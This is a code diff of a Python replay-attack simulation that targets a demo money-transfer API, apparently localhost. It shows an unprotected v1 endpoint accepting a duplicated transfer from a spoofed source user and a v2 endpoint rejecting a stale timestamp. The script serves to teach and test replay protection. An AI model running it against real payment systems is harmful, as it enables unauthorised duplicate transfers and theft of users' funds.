@@ -9,51 +9,65 @@ import requests
 import sys
 import time
 
-def run_replay_attack(target_url: str, token: str, payload_str: str, headers_str: str):
+def run_replay_attack(target_url: str, token: str, from_user_id: int = 1, to_user_id: int = 2, amount: float = 100):
     """
-    Execute replay attack: Wait for timestamp to expire, then resend request.
-    V1 should accept. V2 should reject with 403.
+    Execute replay attack: Send same request twice.
+    V1 should accept both. V2 should reject with expired timestamp.
+    
+    Args:
+        target_url: API base URL
+        token: Authentication token
+        from_user_id: Source user ID
+        to_user_id: Destination user ID
+        amount: Transfer amount
     """
     try:
-        # Parse payload and headers
-        payload = json.loads(payload_str) if payload_str else {}
-        original_headers = json.loads(headers_str) if headers_str else {}
-        
         # Determine API version
         api_version = "v1" if "/v1/" in target_url else "v2"
         
         url = f"{target_url}/transfer"
+        payload = {"to_user_id": to_user_id, "amount": amount}
         
-        # Prepare headers
         if api_version == "v1":
+            payload["from_user_id"] = from_user_id
             headers = {}
         else:
+            # V2: Use old timestamp to trigger replay protection
+            old_timestamp = "2026-01-01T10:00:00"  # Very old timestamp
             headers = {
                 "Authorization": f"Bearer {token}",
-                "X-Timestamp": original_headers.get("X-Timestamp", "")
+                "X-Timestamp": old_timestamp
             }
         
-        # Get original timestamp
-        original_timestamp = original_headers.get("X-Timestamp", "N/A")
-        
-        print(f"Waiting 11 seconds for timestamp to expire...", file=sys.stderr)
-        time.sleep(11)
-        
-        # Attempt to replay the request with the OLD timestamp
+        # Attempt to replay the request
         response = requests.post(url, json=payload, headers=headers, timeout=60)
         
         # Analyze results
         if response.status_code == 200:
+            if api_version == "v1":
+                # V1: Try sending again (replay)
+                response2 = requests.post(url, json=payload, headers=headers, timeout=60)
+                if response2.status_code == 200:
+                    return {
+                        "success": True,
+                        "message": f"🚨 REPLAY ATTACK SUCCESSFUL! Same request accepted twice (user {from_user_id} → user {to_user_id}, {amount} FCFA).",
+                        "details": {
+                            "from_user_id": from_user_id,
+                            "to_user_id": to_user_id,
+                            "amount": amount,
+                            "replays_successful": 2,
+                            "total_stolen": amount * 2,
+                            "status_code": response.status_code,
+                            "vulnerability": "No timestamp verification",
+                            "severity": "CRITICAL"
+                        }
+                    }
             return {
                 "success": True,
-                "message": "🚨 REPLAY ATTACK SUCCESSFUL! Request accepted despite expired timestamp.",
+                "message": "🚨 REPLAY ATTACK SUCCESSFUL! Request accepted.",
                 "details": {
-                    "original_timestamp": original_timestamp,
-                    "age_seconds": "11+",
                     "status_code": response.status_code,
-                    "response": response.json(),
-                    "vulnerability": "No timestamp verification",
-                    "severity": "HIGH"
+                    "response": response.json()
                 }
             }
         elif response.status_code == 403:
@@ -61,9 +75,7 @@ def run_replay_attack(target_url: str, token: str, payload_str: str, headers_str
                 "success": False,
                 "message": "✅ REPLAY ATTACK BLOCKED! Request rejected due to expired timestamp.",
                 "details": {
-                    "original_timestamp": original_timestamp,
                     "status_code": response.status_code,
-                    "response": response.text,
                     "protection": "Timestamp verification (max 10s)"
                 }
             }
@@ -72,8 +84,7 @@ def run_replay_attack(target_url: str, token: str, payload_str: str, headers_str
                 "success": False,
                 "message": "✅ REPLAY ATTACK BLOCKED! Invalid timestamp format.",
                 "details": {
-                    "status_code": response.status_code,
-                    "response": response.text
+                    "status_code": response.status_code
                 }
             }
         else:
@@ -103,12 +114,13 @@ def main():
     parser = argparse.ArgumentParser(description="Replay Attack Simulation")
     parser.add_argument("--target", required=True, help="Target API URL (e.g., http://localhost:8000/v1)")
     parser.add_argument("--token", required=True, help="Authentication token")
-    parser.add_argument("--payload", required=True, help="Original request payload (JSON string)")
-    parser.add_argument("--headers", default="{}", help="Original request headers (JSON string)")
+    parser.add_argument("--from-user", type=int, default=1, help="Source user ID (default: 1)")
+    parser.add_argument("--to-user", type=int, default=2, help="Destination user ID (default: 2)")
+    parser.add_argument("--amount", type=float, default=100, help="Transfer amount (default: 100)")
     
     args = parser.parse_args()
     
-    result = run_replay_attack(args.target, args.token, args.payload, args.headers)
+    result = run_replay_attack(args.target, args.token, args.from_user, args.to_user, args.amount)
     print(json.dumps(result, indent=2))
     
     sys.exit(0 if result["success"] else 1)
